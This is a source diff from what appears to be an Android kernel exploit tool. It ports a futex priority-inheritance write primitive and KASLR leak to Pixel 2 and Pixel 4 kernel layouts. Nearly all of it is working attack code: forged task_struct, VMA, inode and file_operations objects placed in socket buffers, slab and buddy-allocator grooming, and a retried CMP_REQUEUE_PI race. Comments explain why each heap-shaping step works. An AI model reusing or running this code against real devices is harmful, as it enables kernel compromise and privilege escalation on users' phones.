@@ -1,5 +1,6 @@
 /*
- * Non-perf 4.14 CVE-2026-43499 write primitive and KASLR leak.
+ * Non-perf CVE-2026-43499 write primitive and KASLR leak for the 4.14 Pixel 4
+ * and 4.4 Pixel 2 ABIs.
  *
  * KASLR leak (app context): a helper child process uses the PI write primitive
  * to replace its own mm->mmap with a pair of fake VMAs whose files expose
@@ -41,11 +42,17 @@ namespace {
     using namespace lsprivilege::kernel;
 
     constexpr size_t kOrder3Size = ORDER3_SIZE;
-    constexpr size_t kMmLimit = MM_STRUCT_SZ;
+
+    const kernel::TargetAbiGeometry &current_abi() {
+        const profile::kernel_offsets *values =
+                session::g_exploit_session.profile.values();
+        return profile::profile_is_linux_4_4(values) ? kernel::PIXEL2_ABI
+                                                     : kernel::PIXEL4_ABI;
+    }
 
     /* Fake read-path objects live between the normal lock slot and fake_task,
      * then every pair slot starts at 0x4000.  All offsets are user-buffer
-     * offsets; the kernel address of slot X is page_base - SKB_DATA_DELTA + X. */
+     * offsets; the kernel address of slot X is page_base - skb_data_delta + X. */
     constexpr size_t kFakeVma1Off = 0x2300;
     constexpr size_t kFakeVma2Off = 0x23c0;
     constexpr size_t kFakeFile1Off = 0x2480;
@@ -82,9 +89,8 @@ namespace {
      * target slab has coalesced to a higher buddy order, those lower-order
      * allocations can split and steal the target order-3 page before the next
      * order-3 payload send, leaving stale mm_struct contents in the page. */
-    constexpr size_t kReclaimMessageBytes = SKB_DATA_DELTA + 0x8000;
     static_assert(kPairBaseOff + (kMaxPairs - 1) * kPairStride + 0x90 <=
-                          kReclaimMessageBytes,
+                          PIXEL4_ABI.reclaim_message_bytes,
                   "fake waiter payload must fit in one order-3 frag");
 
     constexpr uint64_t kMapMagic1 = 0x1111222233334444ULL;
@@ -138,6 +144,7 @@ namespace {
         uintptr_t fake_task = 0;
     };
     PendingSelect g_pending;
+
 
     struct LeakIpc final {
         int32_t ok = 0;
@@ -250,7 +257,11 @@ namespace {
                        WEXITED | WNOWAIT) == 0) {
                 return;
             }
-            if (errno != EINTR) return;
+            if (errno != EINTR) {
+                pr_warning("[select-spray] waitid zombie pid=%d errno=%d\n",
+                           child, errno);
+                return;
+            }
         }
     }
 
@@ -434,6 +445,35 @@ namespace {
         return warm_group(3712, 400, 1);
     }
 
+    /* Exiting tasks leave their mm borrowed as the CPU's lazy active_mm when
+     * the next task is idle or a kernel thread.  Each such CPU holds an
+     * mm_count reference until it next switches to a user task, which can pin
+     * the leak child's mm_struct long after it was reaped.  Run a short user
+     * thread on every allowed CPU so any borrowed mm reference is released. */
+    void *cpu_ping_thread(void *arg) {
+        const int32_t cpu = static_cast<int32_t>(reinterpret_cast<intptr_t>(arg));
+        cpu_set_t set;
+        CPU_ZERO(&set);
+        CPU_SET(static_cast<size_t>(cpu), &set);
+        if (sched_setaffinity(0, sizeof(set), &set) != 0) return nullptr;
+        for (int32_t spin = 0; spin < 100000; spin++) {
+            if (sched_getcpu() == cpu) break;
+            sched_yield();
+        }
+        return nullptr;
+    }
+
+    void release_lazy_active_mm_refs() {
+        const long ncpu = sysconf(_SC_NPROCESSORS_ONLN);
+        const long limit = std::min<long>(ncpu > 0 ? ncpu : 1, CPU_SETSIZE);
+        for (long cpu = 0; cpu < limit; cpu++) {
+            pthread_t tid;
+            void *arg = reinterpret_cast<void *>(static_cast<intptr_t>(cpu));
+            if (pthread_create(&tid, nullptr, cpu_ping_thread, arg) != 0) continue;
+            (void) pthread_join(tid, nullptr);
+        }
+    }
+
     void create_reclaim_pool() {
         g_heap.reclaim_senders.clear();
         for (size_t i = 0; i < kReclaimSocketPairs; i++) {
@@ -542,26 +582,31 @@ namespace {
         put64(skb, w0_off + 0x48, 0);
     }
 
-    void fill_fake_task(unsigned char *skb) {
-        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(FAKE_TASK_USAGE_OFF), 0x100);
-        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(FAKE_TASK_PRIO_OFF),
+    void fill_fake_task(unsigned char *skb,
+                        const kernel::TargetAbiGeometry &abi) {
+        const kernel::FakeTaskGeometry &ft = abi.fake_task;
+        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.usage_off), 0x100);
+        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.prio_off),
               static_cast<uint32_t>(FAKE_TASK_PRIO));
-        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(FAKE_TASK_NORMAL_PRIO_OFF),
+        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.normal_prio_off),
               static_cast<uint32_t>(FAKE_TASK_PRIO));
-        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(FAKE_TASK_PI_LOCK_OFF), 0);
-        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(FAKE_TASK_PI_WAITERS_OFF), 0);
-        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(FAKE_TASK_PI_WAITERS_OFF) + 8, 0);
-        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(FAKE_TASK_TASK_GROUP_OFF),
+        put32(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.pi_lock_off), 0);
+        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.pi_waiters_off), 0);
+        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.pi_waiters_off) + 8, 0);
+        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.task_group_off),
               profile::slide_root_task_group());
-        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(FAKE_TASK_PI_TOP_TASK_OFF),
-              profile::slide_init_task());
-        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(FAKE_TASK_PI_BLOCKED_ON_OFF), 0);
+        if (ft.pi_top_task_off != 0) {
+            put64(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.pi_top_task_off),
+                  profile::slide_init_task());
+        }
+        put64(skb, FAKE_TASK_OFF + static_cast<size_t>(ft.pi_blocked_on_off), 0);
     }
 
     void fill_fake_path(unsigned char *skb, uintptr_t payload_base,
                         uintptr_t fake_file, uintptr_t fake_inode,
                         size_t dentry_off, size_t file_off, size_t inode_off,
-                        uint64_t magic_start, uintptr_t vm_next) {
+                        uint64_t magic_start, uintptr_t vm_next,
+                        uint64_t mm_binfmt_off) {
         const uintptr_t fake_mount = payload_base + kFakeMountOff;
         const uintptr_t fake_vfsmount = fake_mount + 0x20;
         const uintptr_t fake_root = payload_base + kFakeRootDentryOff;
@@ -590,7 +635,8 @@ namespace {
         put64(skb, file_off + 0x38, 0x1000);
 
         /* Fake inode: only i_sb/i_ino are read by show_map_vma. */
-        const uint64_t binfmt_addr = static_cast<uint64_t>(g_leak_owner_mm) + MM_BINFMT_OFF;
+        const uint64_t binfmt_addr =
+                static_cast<uint64_t>(g_leak_owner_mm) + mm_binfmt_off;
         const uint64_t word_addr = binfmt_addr + (magic_start == kMapMagic1 ? 0 : 4);
         put64(skb, inode_off + 0x28, word_addr - 0x10);
         put64(skb, inode_off + 0x40, 0);
@@ -623,11 +669,12 @@ namespace {
                        const profile::SigreturnLayout &layout,
                        uintptr_t image_base, PageMode mode,
                        uintptr_t fixed_value, bool value_from_fops,
-                       uintptr_t *value_out) {
+                       uintptr_t *value_out,
+                       const kernel::TargetAbiGeometry &abi) {
         const uintptr_t payload_base =
-                page_base - static_cast<uintptr_t>(SKB_DATA_DELTA);
+                page_base - static_cast<uintptr_t>(abi.skb_data_delta);
         memset(skb, 0, SKB_SEND_SIZE);
-        fill_fake_task(skb);
+        fill_fake_task(skb, abi);
 
         if (mode == PageMode::Leak) {
             g_heap.payload_base = payload_base;
@@ -643,10 +690,10 @@ namespace {
             const uintptr_t inode2 = payload_base + kFakeInode2Off;
             fill_fake_path(skb, payload_base, file1, inode1,
                            kFakeDentry1Off, kFakeFile1Off, kFakeInode1Off,
-                           kMapMagic1, vma2);
+                           kMapMagic1, vma2, abi.mm_binfmt_off);
             fill_fake_path(skb, payload_base, file2, inode2,
                            kFakeDentry2Off, kFakeFile2Off, kFakeInode2Off,
-                           kMapMagic2, 0);
+                           kMapMagic2, 0, abi.mm_binfmt_off);
             g_heap.fake_vma = vma1;
             g_heap.fake_inode = inode1;
             g_heap.pair_base = payload_base + kPairBaseOff;
@@ -675,15 +722,16 @@ namespace {
             auto text = [image_base](uint64_t off) -> uint64_t {
                 return static_cast<uint64_t>(image_base) + off;
             };
+            const kernel::FileOpsGeometry &fo = abi.fops;
             put64(skb, FOPS_OFF + 0x00, 0);
             put64(skb, FOPS_OFF + 0x08, text(*layout.noop_llseek_off));
             put64(skb, FOPS_OFF + 0x10, text(*layout.configfs_read_off));
             put64(skb, FOPS_OFF + 0x18, text(*layout.configfs_write_off));
-            put64(skb, FOPS_OFF + 0x48, text(*layout.ashmem_ioctl_off));
-            put64(skb, FOPS_OFF + 0x50, text(*layout.ashmem_compat_ioctl_off));
-            put64(skb, FOPS_OFF + 0x58, text(*layout.ashmem_mmap_off));
-            put64(skb, FOPS_OFF + 0x60, text(*layout.ashmem_open_off));
-            put64(skb, FOPS_OFF + 0x70, text(*layout.ashmem_release_off));
+            put64(skb, FOPS_OFF + fo.ioctl_off, text(*layout.ashmem_ioctl_off));
+            put64(skb, FOPS_OFF + fo.compat_ioctl_off, text(*layout.ashmem_compat_ioctl_off));
+            put64(skb, FOPS_OFF + fo.mmap_off, text(*layout.ashmem_mmap_off));
+            put64(skb, FOPS_OFF + fo.open_off, text(*layout.ashmem_open_off));
+            put64(skb, FOPS_OFF + fo.release_off, text(*layout.ashmem_release_off));
         }
 
         g_heap.payload_base = payload_base;
@@ -727,7 +775,9 @@ namespace {
                    static_cast<long long>(now.tv_nsec - t_spray.tv_nsec) / 1000000LL;
         };
 
-        const size_t mm_objs_per_slab = kOrder3Size / kMmLimit;
+        const auto &abi = current_abi();
+        const size_t reclaim_message_bytes = abi.reclaim_message_bytes;
+        const size_t mm_objs_per_slab = kOrder3Size / abi.mm_struct_stride;
         const size_t prepare_count = 8 * mm_objs_per_slab;
         const size_t spray_count = kSpraySlabs * mm_objs_per_slab;
         const size_t pre_count = mm_objs_per_slab - 1;
@@ -750,7 +800,7 @@ namespace {
         int32_t cpu_count = static_cast<int32_t>(sysconf(_SC_NPROCESSORS_ONLN));
         if (cpu_count <= 0) cpu_count = 1;
         auto *ks = lsprivilege::kernelsnitch::context_init(
-                kMmLimit, MM_ORDER, static_cast<size_t>(cpu_count),
+                abi.mm_struct_stride, MM_ORDER, static_cast<size_t>(cpu_count),
                 KERNELSNITCH_COLLISIONS, 0, static_cast<size_t>(main_cpu()));
         if (!ks) {
             cleanup_heap_state(true);
@@ -777,15 +827,46 @@ namespace {
         g_leak_gate_read = exit_gate[0];
         g_leak_gate_write = exit_gate[1];
         /* Fill the target slab with a single uninterrupted allocation burst.
-         * 35 pre children, the leak child, and 36 post children cover any
-         * 36-slot slab boundary around the leak child.  Opening memfds / reaping
-         * starts only after all 72 objects are allocated, so background
-         * allocations cannot land in the target slab. */
-        for (size_t i = 0; i < g_heap.pre_children.size(); i++)
+         * one slab minus one pre children, the leak child, and one slab of post
+         * children cover any partial-slab offset and slab boundary around the
+         * leak child.  Opening memfds / reaping starts only after all objects
+         * are allocated, so background allocations cannot land in the target
+         * slab.
+         *
+         * Between every child fork, queue one persistent order-3 SKB message.
+         * The message allocates both a kmalloc-4k linear head and an order-3
+         * data frag, so any free order-3 buddy released while the mm_struct
+         * cache grows is immediately consumed and pinned by this queued SKB
+         * (or by a pinned task/sighand/signal slab).  Without this, the target
+         * slab's order-3 buddy can be freed later during the long collision
+         * wait, letting the target slab coalesce into a higher buddy order so
+         * the post-free order-3 reclaim burst misses it. */
+        const int32_t pin_sender = make_pool_socketpair();
+        auto pin_order3_buddy = [&]() {
+            if (pin_sender < 0) return;
+            struct iovec pin_iov {};
+            pin_iov.iov_base = skb_buffer.get();
+            pin_iov.iov_len = reclaim_message_bytes;
+            struct msghdr pin_msg {};
+            pin_msg.msg_iov = &pin_iov;
+            pin_msg.msg_iovlen = 1;
+            const ssize_t sent = sendmsg(pin_sender, &pin_msg, MSG_DONTWAIT);
+            if (sent != static_cast<ssize_t>(reclaim_message_bytes)) {
+                pr_warning("[select-spray] order3 pin send ret=%zd errno=%d\n",
+                           sent, errno);
+            }
+        };
+        pin_order3_buddy();
+        for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
             g_heap.pre_children[i] = clone_worker_child();
+            pin_order3_buddy();
+        }
         const pid_t leak_child = clone_leak_child();
-        for (size_t i = 0; i < g_heap.post_children.size(); i++)
+        pin_order3_buddy();
+        for (size_t i = 0; i < g_heap.post_children.size(); i++) {
             g_heap.post_children[i] = clone_worker_child();
+            pin_order3_buddy();
+        }
         g_leak_start_read = -1;
         g_leak_start_write = -1;
         g_leak_gate_read = -1;
@@ -801,12 +882,12 @@ namespace {
             g_heap.post_memfds[i] = open_proc_mem(g_heap.post_children[i]);
             (void) kill(g_heap.post_children[i], SIGKILL);
         }
-        /* Keep at least one zombie in every four consecutive child slots so
-         * each task_struct (8 objects/slab) and sighand (15 objects/slab) slab
-         * allocated by the burst stays pinned.  Their order-3 slab pages keep
-         * the target mm_struct slab's order-3 buddy allocated until the reclaim
-         * SKBs have captured the target page, without retaining dozens of live
-         * child processes (Android's phantom-process limit is 32). */
+        /* Keep at least one zombie in every four consecutive child slots.
+         * Each task_struct slab holds 8 objects and sighand/signal hold 15/32,
+         * so every slab allocated during the burst retains a zombie.  Their
+         * order-3 slab pages keep the target mm_struct slab's order-3 buddy
+         * allocated until the reclaim SKBs have captured the target page,
+         * while staying under Android's 32 phantom-process limit. */
         for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
             if ((i % 4) == 0) {
                 wait_for_zombie_noreap(g_heap.pre_children[i]);
@@ -904,7 +985,7 @@ namespace {
         if (!build_payload(skb_buffer.get(), base,
                            session::g_exploit_session.profile.sigreturn_layout(),
                            image_base, mode, fixed_value, value_from_fops,
-                           value_out)) {
+                           value_out, abi)) {
             pr_warning("[select-spray] payload build rejected\n");
             cleanup_heap_state(true);
             return 0;
@@ -944,56 +1025,22 @@ namespace {
 
         struct iovec iov {};
         iov.iov_base = skb_buffer.get();
-        iov.iov_len = kReclaimMessageBytes;
+        iov.iov_len = reclaim_message_bytes;
         struct msghdr msg {};
         msg.msg_iov = &iov;
         msg.msg_iovlen = 1;
 
         const ssize_t shaped = sendmsg(shaping[0], &msg, 0);
-        if (shaped != static_cast<ssize_t>(kReclaimMessageBytes)) {
+        if (shaped != static_cast<ssize_t>(reclaim_message_bytes)) {
             pr_warning("[select-spray] shaping sendmsg ret=%zd errno=%d\n", shaped, errno);
         }
-        create_reclaim_pool();
-        kernel::pin_to_core(static_cast<size_t>(main_cpu()));
-        for (int32_t i = 0; i < 4; i++) sched_yield();
-        for (size_t i = 0; i < g_heap.pre_memfds.size(); i++) {
-            if (g_heap.pre_memfds[i] >= 0) {
-                close(g_heap.pre_memfds[i]);
-                g_heap.pre_memfds[i] = -1;
-            }
-        }
-        for (size_t i = 0; i + 1 < g_heap.post_memfds.size(); i++) {
-            if (g_heap.post_memfds[i] >= 0) {
-                close(g_heap.post_memfds[i]);
-                g_heap.post_memfds[i] = -1;
-            }
-        }
-        for (size_t i = 0; i < g_heap.spray_memfds.size(); i += mm_objs_per_slab) {
-            if (g_heap.spray_memfds[i] >= 0) {
-                close(g_heap.spray_memfds[i]);
-                g_heap.spray_memfds[i] = -1;
-            }
-        }
-        /*
-         * Pixel 4 mm_struct slab objects are 896 bytes (<1024), so SLUB's
-         * per-CPU partial budget is 13 objects instead of 6.  The pre/post and
-         * six spray slabs only put a handful of partial slabs on the per-CPU
-         * list, which means the target slab stays frozen there (or is kept on
-         * the node partial list below min_partial=5) and is never returned to
-         * the buddy allocator.  Free one mm object from each of the eight
-         * prepare slabs as well so the CPU partial list exceeds 13 objects;
-         * SLUB then unfreezes/drains the earlier slabs to the node partial
-         * list, where closing the leak memfd pushes the now-empty target slab
-         * out to the buddy allocator for the SKB order-3 reclaim.
-         */
-        for (size_t i = 0; i < g_heap.prepare_memfds.size(); i += mm_objs_per_slab) {
-            if (g_heap.prepare_memfds[i] >= 0) {
-                close(g_heap.prepare_memfds[i]);
-                g_heap.prepare_memfds[i] = -1;
-            }
-        }
+        /* Consume the shaping SKB's order-3 frag during prefill rather than
+         * leaving a fresh free order-3 page in the buddy list ahead of the
+         * target slab. */
         close(shaping[0]);
         close(shaping[1]);
+        create_reclaim_pool();
+        kernel::pin_to_core(static_cast<size_t>(main_cpu()));
         for (int32_t i = 0; i < 4; i++) sched_yield();
 
         std::vector<int32_t> reclaim_fds;
@@ -1012,7 +1059,7 @@ namespace {
                     if (!active[i]) continue;
                     errno = 0;
                     const ssize_t sent = sendmsg(reclaim_fds[i], &msg, MSG_DONTWAIT);
-                    if (sent == static_cast<ssize_t>(kReclaimMessageBytes)) {
+                    if (sent == static_cast<ssize_t>(reclaim_message_bytes)) {
                         count++;
                         progress = true;
                     } else {
@@ -1039,9 +1086,41 @@ namespace {
             pr_warning("[select-spray] post-prefill warmed heads=%zu/%zu\n",
                        warmed_heads, kReclaimMsgsTarget * 2);
         }
+        release_lazy_active_mm_refs();
+        /* Keep the target slab full and pinned while the long prefill/warmup
+         * runs, then release it in one tight window.  Free the leak object
+         * first: that freezes the target slab on the per-CPU partial list.
+         * Freeing the remaining pre/post objects then leaves the frozen slab
+         * empty, and closing one object from each spray/prepare slab drives
+         * the CPU partial drain that discards the empty target slab to the
+         * buddy allocator immediately before the reclaim burst. */
         if (g_heap.leak_memfd >= 0) {
             close(g_heap.leak_memfd);
             g_heap.leak_memfd = -1;
+        }
+        for (size_t i = 0; i < g_heap.pre_memfds.size(); i++) {
+            if (g_heap.pre_memfds[i] >= 0) {
+                close(g_heap.pre_memfds[i]);
+                g_heap.pre_memfds[i] = -1;
+            }
+        }
+        for (size_t i = 0; i + 1 < g_heap.post_memfds.size(); i++) {
+            if (g_heap.post_memfds[i] >= 0) {
+                close(g_heap.post_memfds[i]);
+                g_heap.post_memfds[i] = -1;
+            }
+        }
+        for (size_t i = 0; i < g_heap.spray_memfds.size(); i += mm_objs_per_slab) {
+            if (g_heap.spray_memfds[i] >= 0) {
+                close(g_heap.spray_memfds[i]);
+                g_heap.spray_memfds[i] = -1;
+            }
+        }
+        for (size_t i = 0; i < g_heap.prepare_memfds.size(); i += mm_objs_per_slab) {
+            if (g_heap.prepare_memfds[i] >= 0) {
+                close(g_heap.prepare_memfds[i]);
+                g_heap.prepare_memfds[i] = -1;
+            }
         }
         const size_t reclaimed = send_reclaim_burst(kReclaimMsgsTarget);
         if (reclaimed < kReclaimMsgsTarget) {
@@ -1104,7 +1183,7 @@ namespace {
         memset(overlay, 0, sizeof(overlay));
         const size_t o = static_cast<size_t>(
                 session::g_exploit_session.profile.sigreturn_layout()
-                        .waiter_off.value_or(0xb0));
+                        .waiter_off.value_or(current_abi().default_waiter_off));
         if (o + 0x50 <= sizeof(overlay)) {
             put64(overlay, o + 0x00, pending.value);
             put64(overlay, o + 0x08, 0);
@@ -1189,9 +1268,34 @@ namespace {
             usleep(1000);
         }
         usleep(session.profile.race_setup_settle_us());
-        errno = 0;
-        (void) support::futex_op(&race.wait_futex, FUTEX_CMP_REQUEUE_PI, 1,
-                                 reinterpret_cast<void *>(1), &race.target_futex, 0);
+        /* The waiter sets waiter_waiting just before entering futex_wait.  If
+         * CMP_REQUEUE_PI runs before its futex_q is queued it returns 0 and no
+         * stale pi_blocked_on is installed, so retry until the waiter is
+         * actually requeued (expected -EDEADLK from the PI chain cycle). */
+        long requeue_ret = 0;
+        for (int32_t requeue_tries = 0; requeue_tries < 500; requeue_tries++) {
+            errno = 0;
+            requeue_ret = support::futex_op(
+                    &race.wait_futex, FUTEX_CMP_REQUEUE_PI, 1,
+                    reinterpret_cast<void *>(1), &race.target_futex, 0);
+            if (requeue_ret != 0 || errno != 0) break;
+            usleep(1000);
+        }
+        (void) requeue_ret;
+        /* Keep the main thread off the waiter's CPU until the consumer has
+         * consumed the stale sigreturn waiter on the waiter's kernel stack;
+         * otherwise a wakeup/preemption on that CPU can reuse the kernel stack
+         * below pt_regs while the chain is dereferencing it. */
+        int32_t moved_cpu = -1;
+        const int32_t cpu_total = static_cast<int32_t>(sysconf(_SC_NPROCESSORS_ONLN));
+        if (cpu_total > 2) {
+            int32_t wait_cpu = (main_cpu() + 2) % cpu_total;
+            if (wait_cpu == consumer_cpu()) wait_cpu = (wait_cpu + 1) % cpu_total;
+            if (wait_cpu != main_cpu()) {
+                kernel::pin_to_core(static_cast<size_t>(wait_cpu));
+                moved_cpu = wait_cpu;
+            }
+        }
 
         struct timespec started {};
         clock_gettime(CLOCK_MONOTONIC, &started);
@@ -1201,7 +1305,7 @@ namespace {
                 pr_warning("sigwrite route_done timeout\n");
                 break;
             }
-            usleep(1000);
+            usleep(10000);
         }
         race.consumer_stop.store(1);
         race.owner_stop.store(1);
@@ -1212,6 +1316,7 @@ namespace {
              * join free thread stacks through VMA lookups. Threads are already
              * stopping (consumer/owner leave); the leak child parks forever. */
             usleep(20000);
+            if (moved_cpu >= 0) kernel::pin_to_core(static_cast<size_t>(main_cpu()));
             return ok;
         }
         const int32_t waiter_error =
@@ -1224,8 +1329,10 @@ namespace {
             pr_warning("sigwrite race teardown error waiter=%d owner=%d consumer=%d done=%d\n",
                        waiter_error, owner_error, consumer_error,
                        race.route_done.load());
+            if (moved_cpu >= 0) kernel::pin_to_core(static_cast<size_t>(main_cpu()));
             return false;
         }
+        if (moved_cpu >= 0) kernel::pin_to_core(static_cast<size_t>(main_cpu()));
         return ok;
     }
 
@@ -1243,7 +1350,8 @@ namespace {
         int32_t cpu_count = static_cast<int32_t>(sysconf(_SC_NPROCESSORS_ONLN));
         if (cpu_count <= 0) cpu_count = 1;
         auto *ks = lsprivilege::kernelsnitch::context_init(
-                kMmLimit, MM_ORDER, static_cast<size_t>(cpu_count),
+                current_abi().mm_struct_stride, MM_ORDER,
+                static_cast<size_t>(cpu_count),
                 KERNELSNITCH_COLLISIONS, 0, static_cast<size_t>(main_cpu()));
         if (!ks) return false;
         lsprivilege::kernelsnitch::context_find_collisions(ks);
@@ -1327,7 +1435,8 @@ namespace {
         uint32_t low = 0, high = 0;
         uint64_t binfmt = 0;
         const uintptr_t link_base = KIMAGE_TEXT_BASE;
-        const uintptr_t link_elf = link_base + static_cast<uintptr_t>(ELF_FORMAT_OFF);
+        const uintptr_t link_elf =
+                link_base + static_cast<uintptr_t>(current_abi().elf_format_off);
         uintptr_t slide = 0;
         {
             const bool mm_ok = leak_current_mm(&own_mm);
